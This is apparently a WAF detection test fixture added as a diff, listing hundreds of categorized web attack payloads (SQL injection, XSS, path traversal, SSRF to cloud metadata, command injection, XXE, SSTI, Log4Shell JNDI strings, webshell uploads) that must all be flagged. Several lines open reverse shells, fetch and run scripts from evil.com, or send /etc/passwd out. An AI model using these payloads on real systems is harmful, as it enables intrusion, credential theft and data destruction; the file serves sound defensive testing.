@@ -1,0 +1,315 @@
+# category<TAB>where<TAB>payload. Every line must be detected at paranoia level 1.
+SQLI	q	' OR '1'='1
+SQLI	q	' OR 1=1--
+SQLI	q	admin'--
+SQLI	q	admin' #
+SQLI	q	admin'/*
+SQLI	q	" OR ""="
+SQLI	q	') OR ('a'='a
+SQLI	q	1 OR 1=1
+SQLI	q	1' AND 1=1 AND '1'='1
+SQLI	q	1' ORDER BY 3--+
+SQLI	q	1 UNION SELECT NULL,NULL,NULL--
+SQLI	q	-1 UNION ALL SELECT username,password FROM users--
+SQLI	q	1 UNION/**/SELECT/**/1,2,3
+SQLI	q	1/*!50000UNION*//*!50000SELECT*/1,2
+SQLI	q	1'; DROP TABLE users--
+SQLI	q	1; WAITFOR DELAY '0:0:5'--
+SQLI	q	1' AND SLEEP(5)--
+SQLI	q	1 AND (SELECT * FROM (SELECT(SLEEP(5)))a)
+SQLI	q	1' AND BENCHMARK(5000000,MD5('a'))--
+SQLI	q	'; EXEC xp_cmdshell 'whoami'--
+SQLI	q	1' AND extractvalue(1,concat(0x7e,version()))--
+SQLI	q	' AND 1=CONVERT(int,@@version)--
+SQLI	q	1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64--
+SQLI	q	1 AND (SELECT COUNT(*) FROM information_schema.tables)>0
+SQLI	q	' UNION SELECT table_name FROM information_schema.tables--
+SQLI	q	1' || pg_sleep(5)--
+SQLI	q	' OR 'x'='x
+SQLI	q	1 OR sleep(5)#
+SQLI	q	' or true--
+SQLI	q	1) OR (1=1
+SQLI	q	' OR 1 LIKE 1--
+SQLI	q	admin' AND '1'='1
+SQLI	q	1 HAVING 1=1
+SQLI	q	1' AND 1=1 UNION SELECT 1,group_concat(0x7e,user()),3--
+SQLI	q	SELECT * FROM users WHERE id=1
+SQLI	q	1'%0aUNION%0aSELECT%0a1,2--
+SQLI	q	1' uNiOn SeLeCt 1,2--
+SQLI	qraw	search=1%2527%2520OR%2520%25271%2527%253D%25271
+SQLI	qraw	search=1%2527%2520UNION%2520SELECT%25201%252C2--
+SQLI	json	' OR 1=1--
+SQLI	form	admin' OR '1'='1
+SQLI	cookie	session=1' OR '1'='1
+SQLI	ua	Mozilla/5.0' UNION SELECT 1,@@version-- 
+SQLI	path	1'%20OR%20'1'%3D'1
+SQLI	q	１' ＯＲ '１'='１
+NOSQLI	qname	username[$ne]
+NOSQLI	jsonraw	{"username": {"$ne": null}, "password": {"$ne": null}}
+NOSQLI	jsonraw	{"username": "admin", "password": {"$regex": ".*"}}
+NOSQLI	q	'; return true; var x='
+NOSQLI	q	' || '1'=='1
+NOSQLI	jsonraw	{"$where": "sleep(5000)"}
+NOSQLI	qname	user[$gt]
+XSS	q	<script>alert(1)</script>
+XSS	q	<ScRiPt>alert(document.cookie)</sCrIpT>
+XSS	q	<img src=x onerror=alert(1)>
+XSS	q	<svg/onload=alert(1)>
+XSS	q	<svg onload=alert`1`>
+XSS	q	"><script>alert(1)</script>
+XSS	q	" onmouseover="alert(1)
+XSS	q	'-alert(1)-'
+XSS	q	javascript:alert(1)
+XSS	q	JaVaScRiPt:alert(1)
+XSS	q	java%0ascript:alert(1)
+XSS	q	<iframe src="javascript:alert(1)">
+XSS	q	<body onload=alert(1)>
+XSS	q	<a href="javascript:alert(1)">click</a>
+XSS	q	&lt;script&gt;alert(1)&lt;/script&gt;
+XSS	q	&#60;script&#62;alert(1)&#60;/script&#62;
+XSS	q	%3Cscript%3Ealert(1)%3C/script%3E
+XSS	q	\u003cscript\u003ealert(1)\u003c/script\u003e
+XSS	q	＜script＞alert(1)＜/script＞
+XSS	q	<scr<!-- -->ipt>alert(1)</script>
+XSS	q	<details open ontoggle=alert(1)>
+XSS	q	<input autofocus onfocus=alert(1)>
+XSS	q	<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+XSS	q	<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+XSS	q	data:text/html,<script>alert(1)</script>
+XSS	q	<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+XSS	q	"-prompt(8)-"
+XSS	q	';alert(String.fromCharCode(88,83,83))//
+XSS	q	<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+XSS	q	<x onclick=alert(1)>click
+XSS	q	<a href=javas&#99;ript:alert(1)>x</a>
+XSS	q	document.location='https://evil.com/?c='+document.cookie
+XSS	q	<img src=x:alert(alt) onerror=eval(src) alt=0>
+XSS	q	<iframe srcdoc='<script>alert(1)</script>'>
+XSS	json	<img src=x onerror=alert(1)>
+XSS	ua	<script>alert(1)</script>
+XSS	referer	https://evil.com/"><script>alert(1)</script>
+XSS	path	%3Cscript%3Ealert(1)%3C%2Fscript%3E
+XSS	cookie	session=<script>alert(1)</script>
+XSS	form	<svg onload=alert(1)>
+PATH_TRAVERSAL	q	../../../../etc/passwd
+PATH_TRAVERSAL	q	..\..\..\windows\win.ini
+PATH_TRAVERSAL	q	....//....//....//etc/passwd
+PATH_TRAVERSAL	q	%2e%2e%2f%2e%2e%2fetc%2fpasswd
+PATH_TRAVERSAL	q	%252e%252e%252fetc%252fpasswd
+PATH_TRAVERSAL	q	/etc/passwd
+PATH_TRAVERSAL	q	/proc/self/environ
+PATH_TRAVERSAL	q	C:\Windows\System32\drivers\etc\hosts
+PATH_TRAVERSAL	q	..%c0%af..%c0%afetc%c0%afpasswd
+PATH_TRAVERSAL	q	../../../../etc/shadow%00.png
+PATH_TRAVERSAL	q	/var/www/html/.env
+PATH_TRAVERSAL	q	..%5c..%5c..%5cboot.ini
+PATH_TRAVERSAL	path	..%2f..%2f..%2fetc%2fpasswd
+PATH_TRAVERSAL	path	%2e%2e%2f%2e%2e%2fetc%2fpasswd
+PATH_TRAVERSAL	path	..%252f..%252fetc%252fpasswd
+PATH_TRAVERSAL	path	.git/config
+PATH_TRAVERSAL	path	.env
+PATH_TRAVERSAL	path	%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+PATH_TRAVERSAL	json	../../../../etc/passwd
+PATH_TRAVERSAL	filename	../../../tmp/evil.sh
+PATH_TRAVERSAL	cookie	lang=../../../../etc/passwd
+RFI	q	php://filter/convert.base64-encode/resource=index.php
+RFI	q	php://input
+RFI	q	data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==
+RFI	q	expect://id
+RFI	q	file:///etc/passwd
+RFI	q	phar://uploads/avatar.jpg/shell.php
+RFI	q	zip://shell.jpg%23payload.php
+RFI	q	gopher://127.0.0.1:6379/_SET%20x%20y
+SSRF	q	http://169.254.169.254/latest/meta-data/iam/security-credentials/
+SSRF	q	http://metadata.google.internal/computeMetadata/v1/
+SSRF	q	http://127.0.0.1:8080/admin
+SSRF	q	http://localhost/server-status
+SSRF	q	http://[::1]:22/
+SSRF	q	http://2130706433/
+SSRF	q	http://0x7f000001/
+SSRF	q	http://0177.0.0.1/
+SSRF	q	http://0/
+SSRF	q	http://127.1/
+SSRF	q	http://user@127.0.0.1/
+SSRF	q	http://spoofed.localtest.me/
+SSRF	q	http://169.254.169.254.nip.io/
+SSRF	q	HTTP://LOCALHOST:6379
+SSRF	json	http://localhost:6379
+SSRF	q	http://[::ffff:127.0.0.1]/
+RCE	q	; cat /etc/passwd
+RCE	q	| id
+RCE	q	&& whoami
+RCE	q	`id`
+RCE	q	$(id)
+RCE	q	;ls -la
+RCE	q	127.0.0.1; ping -c 3 evil.com
+RCE	q	x||curl http://evil.com/shell.sh|sh
+RCE	q	;wget http://evil.com/x -O /tmp/x
+RCE	q	;c'a't /e"t"c/pa\s\swd
+RCE	q	;cat${IFS}/etc/passwd
+RCE	q	{cat,/etc/passwd}
+RCE	q	;bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+RCE	q	nc -e /bin/sh 10.0.0.1 4444
+RCE	q	| powershell -enc SQBFAFgA
+RCE	q	& ping -n 5 127.0.0.1 &
+RCE	q	; sleep 10
+RCE	q	%0aid
+RCE	q	a\nwhoami
+RCE	q	<?php system($_GET['cmd']); ?>
+RCE	q	require('child_process').exec('id')
+RCE	q	__import__('os').system('id')
+RCE	q	Runtime.getRuntime().exec("calc")
+RCE	q	; more /etc/passwd
+RCE	q	| tail -n 5 /var/log/auth.log
+RCE	q	$(curl evil.com)
+RCE	q	|| python3 -c 'import os'
+RCE	ua	() { :; }; /bin/bash -c "cat /etc/passwd"
+RCE	header:X-Api-Version	() { :;}; echo vulnerable
+RCE	json	; cat /etc/passwd
+RCE	cookie	pref=x|id
+RCE	q	cmd.exe /c dir
+RCE	q	IEX(New-Object Net.WebClient).DownloadString('http://evil.com/a.ps1')
+LDAPI	q	*)(uid=*))(|(uid=*
+LDAPI	q	admin)(&)
+LDAPI	q	*)(|(objectClass=*)
+LDAPI	q	admin*)((|userPassword=*)
+XXE	xml	<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+XXE	xml	<!DOCTYPE foo SYSTEM "http://evil.com/evil.dtd"><foo/>
+XXE	xml	<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>
+XXE	json	<!DOCTYPE x [<!ENTITY a SYSTEM 'file:///etc/passwd'>]>
+XXE	xml	<?xml version="1.0"?><!DOCTYPE data [<!ENTITY % dtd SYSTEM "http://evil.com/x.dtd"> %dtd;]><data/>
+SSTI	q	{{7*7}}
+SSTI	q	${7*7}
+SSTI	q	#{7*7}
+SSTI	q	<%= 7*7 %>
+SSTI	q	*{7*7}
+SSTI	q	{{config.items()}}
+SSTI	q	{{''.__class__.__mro__[1].__subclasses__()}}
+SSTI	q	{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+SSTI	q	${T(java.lang.Runtime).getRuntime().exec('id')}
+SSTI	q	<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+SSTI	q	#set($x=$class.inspect("java.lang.Runtime"))
+SSTI	q	{{constructor.constructor('alert(1)')()}}
+SSTI	q	{php}echo `id`;{/php}
+SSTI	q	{{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}
+SSTI	json	{{7*'7'}}{{config}}{{''.__class__}}
+JAVA	q	${jndi:ldap://evil.com/a}
+JAVA	ua	${jndi:ldap://evil.com/a}
+JAVA	header:X-Api-Version	${jndi:ldap://evil.com/a}
+JAVA	q	${${lower:j}ndi:${lower:l}dap://evil.com/a}
+JAVA	q	${${::-j}${::-n}${::-d}${::-i}:${::-r}${::-m}${::-i}://evil.com/a}
+JAVA	q	${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//evil.com/a}
+JAVA	cookie	session=${jndi:rmi://evil.com/x}
+JAVA	header:Referer	${jndi:dns://evil.com/x}
+JAVA	q	rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7
+JAVA	jsonraw	{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://evil.com/a","autoCommit":true}
+JAVA	qname	class.module.classLoader.resources.context.parent.pipeline.first.pattern
+JAVA	header:X-Custom	%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)}
+JAVA	q	%24%7Bjndi%3Aldap%3A%2F%2Fevil.com%2Fa%7D
+HEADER_INJECTION	qraw	redirect=%0d%0aSet-Cookie:%20admin=true
+HEADER_INJECTION	q	/home%0d%0aLocation:%20http://evil.com
+HEADER_INJECTION	header:X-Original-URL	/admin
+HEADER_INJECTION	header:X-Rewrite-URL	/admin/users
+PROTOTYPE_POLLUTION	qname	__proto__[isAdmin]
+PROTOTYPE_POLLUTION	qname	constructor[prototype][isAdmin]
+PROTOTYPE_POLLUTION	jsonraw	{"__proto__": {"isAdmin": true}}
+PROTOTYPE_POLLUTION	jsonraw	{"constructor": {"prototype": {"isAdmin": true}}}
+PROTOTYPE_POLLUTION	qname	a.__proto__.polluted
+SCANNER	ua	sqlmap/1.7.2#stable (https://sqlmap.org)
+SCANNER	ua	Mozilla/5.00 (Nikto/2.1.6) (Evasions:None) (Test:007793)
+SCANNER	ua	Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)
+SCANNER	ua	Fuzz Faster U Fool v2.1.0
+SCANNER	ua	Nuclei - Open-source project (github.com/projectdiscovery/nuclei)
+SCANNER	ua	WPScan v3.8.22 (https://wpscan.com/wordpress-security-scanner)
+SCANNER	ua	gobuster/3.6
+SCANNER	header:Acunetix-Aspect	enabled
+SCANNER	q	http://x1y2z3.oastify.com
+SCANNER	header:X-Scanner	Netsparker
+FILE_UPLOAD	filename	shell.php
+FILE_UPLOAD	filename	shell.php.jpg
+FILE_UPLOAD	filename	shell.pHp5
+FILE_UPLOAD	filename	avatar.jsp
+FILE_UPLOAD	filename	.htaccess
+FILE_UPLOAD	filename	x.aspx;.jpg
+FILE_UPLOAD	filename	payload.exe
+RCE	filecontent	<?php system($_GET['c']); ?>
+FILE_UPLOAD	filecontent	<%@ page import="java.io.*" %><% Runtime.getRuntime().exec(request.getParameter("c")); %>
+# --- second batch, written after tuning: see README in this folder ---
+SQLI	q	1'||(select extractvalue(xmltype('<?xml version="1.0"?><!DOCTYPE root [ <!ENTITY % x SYSTEM "http://e.com/"> %x;]>'),'/l') from dual)||'
+SQLI	q	1 AND 1=1-- -
+SQLI	q	' AND 'a'<>'b
+SQLI	q	1' GROUP BY CONCAT(version(),FLOOR(RAND(0)*2)) HAVING MIN(0)--
+SQLI	q	' UNION SELECT 1,load_file('/etc/passwd')--
+SQLI	q	1'XOR(if(now()=sysdate(),sleep(5),0))XOR'Z
+SQLI	q	-1' OR 3*2*1=6 AND 000909=000909 --
+SQLI	q	'+(select*from(select(sleep(5)))a)+'
+SQLI	q	1;SELECT pg_sleep(5)
+SQLI	q	') UNION SELECT NULL--
+SQLI	q	x' AnD 1=0 UnIoN aLl SeLeCt 1--
+SQLI	q	1 or 1 = 1
+SQLI	q	999999.9 union all select 0x31303235343830303536
+SQLI	q	' OR username IS NOT NULL OR username = '
+SQLI	q	%27%20or%20%27x%27%3D%27x
+SQLI	q	admin'||'
+XSS	q	<img/src/onerror=alert(1)>
+XSS	q	<svg><script>alert&#40;1&#41;</script>
+XSS	q	<a href="jAvAsCrIpT&colon;alert&lpar;1&rpar;">X</a>
+XSS	q	<video><source onerror="alert(1)">
+XSS	q	<marquee onstart=alert(1)>
+XSS	q	"autofocus onfocus=alert(1) x="
+XSS	q	<img src=`x`onerror=alert(1)>
+XSS	q	<<script>alert(1)//<</script>
+XSS	q	%253Cscript%253Ealert(1)%253C%252Fscript%253E
+XSS	q	javascript&#58;alert(1)
+XSS	q	<svg><a xlink:href="javascript:alert(1)"><text x="20" y="20">X</text></a></svg>
+XSS	q	<img src=1 onerror=\u0061lert(1)>
+XSS	q	top['al'+'ert'](1)
+XSS	q	<audio src onloadstart=alert(1)>
+XSS	q	"><img src=x onerror=prompt(1)>
+XSS	q	<base href="javascript:/a/-alert(1)///////">
+XSS	q	<form action=javascript:alert(1)><input type=submit>
+XSS	q	<embed src=data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==>
+XSS	q	';window['ale'+'rt'](1);//
+PATH_TRAVERSAL	q	....\\....\\etc\\passwd
+PATH_TRAVERSAL	q	/..;/..;/etc/passwd
+PATH_TRAVERSAL	q	%2e%2e/%2e%2e/%2e%2e/etc/passwd
+PATH_TRAVERSAL	q	..././..././etc/passwd
+PATH_TRAVERSAL	q	/proc/1/cmdline
+PATH_TRAVERSAL	q	c:\boot.ini
+PATH_TRAVERSAL	q	%u2216..%u2216..%u2216windows%u2216win.ini
+RCE	q	|cat /etc/passwd
+RCE	q	;/usr/bin/id
+RCE	q	`cat /etc/passwd`
+RCE	q	& nslookup evil.com &
+RCE	q	$(wget -qO- http://evil.com/x.sh | sh)
+RCE	q	;echo${IFS}hacked
+RCE	q	| bash -c 'id'
+RCE	q	a;sleep${IFS}5
+RCE	q	%0Acat%20/etc/passwd
+RCE	q	\nping -c 10 127.0.0.1\n
+RCE	q	|| uname -a
+RCE	q	; nc 10.0.0.1 4444 -e /bin/bash
+RCE	q	x && curl -d @/etc/passwd evil.com
+RCE	q	;python -c 'import socket,subprocess,os'
+RCE	q	| whoami
+RCE	q	; rm -rf /
+SSRF	q	http://127.0.0.1.nip.io
+SSRF	q	http://[0:0:0:0:0:ffff:127.0.0.1]
+SSRF	q	dict://127.0.0.1:11211/stat
+SSRF	q	http://169.254.169.254/computeMetadata/v1/
+SSRF	q	http://100.100.100.200/latest/meta-data/
+SSRF	q	http://0.0.0.0:6379
+SSTI	q	{{ ''.__class__.__base__.__subclasses__() }}
+SSTI	q	{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+SSTI	q	${{7*7}}
+SSTI	q	<%= system('id') %>
+SSTI	q	#{'freemarker.template.utility.Execute'?new()('id')}
+JAVA	q	${jndi:${lower:l}${lower:d}a${lower:p}://evil.com/a}
+JAVA	q	${${upper:j}ndi:ldap://x}
+JAVA	q	${j${::-n}di:ldap://x}
+JAVA	q	${jndi:ldap://127.0.0.1#evil.com:1389/a}
+XXE	xml	<!DOCTYPE r [<!ELEMENT r ANY><!ENTITY sp SYSTEM "http://x.com/">]><r>&sp;</r>
+PROTOTYPE_POLLUTION	qname	__proto__.toString
+PROTOTYPE_POLLUTION	jsonraw	{"a":{"__proto__":{"b":1}}}
+NOSQLI	qname	password[$regex]
+NOSQLI	jsonraw	{"username":{"$gt":""},"password":{"$gt":""}}
